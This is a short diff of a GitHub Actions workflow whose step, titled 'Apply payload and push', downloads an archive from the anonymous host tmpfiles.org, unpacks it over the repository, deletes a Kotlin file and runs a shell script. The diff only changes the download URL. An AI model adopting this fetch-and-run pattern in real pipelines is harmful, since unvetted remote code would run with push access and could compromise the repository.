@@ -16,7 +16,7 @@ jobs:
       - name: Apply payload and push
         run: |
           set -e
-          curl -fsSL -o /tmp/payload.tar.gz https://tmpfiles.org/dl/wPAipOJwTtMY/v032-payload.tar.gz
+          curl -fsSL -o /tmp/payload.tar.gz https://tmpfiles.org/dl/1798577992.314212e52fa4011e/wPAipOJwTtMY/v032-payload.tar.gz
           tar -xzf /tmp/payload.tar.gz -C .
           git rm -q app/src/main/kotlin/com/cameleonnbss/multiandroid/hub/Setup.kt
           sh tools/check.sh
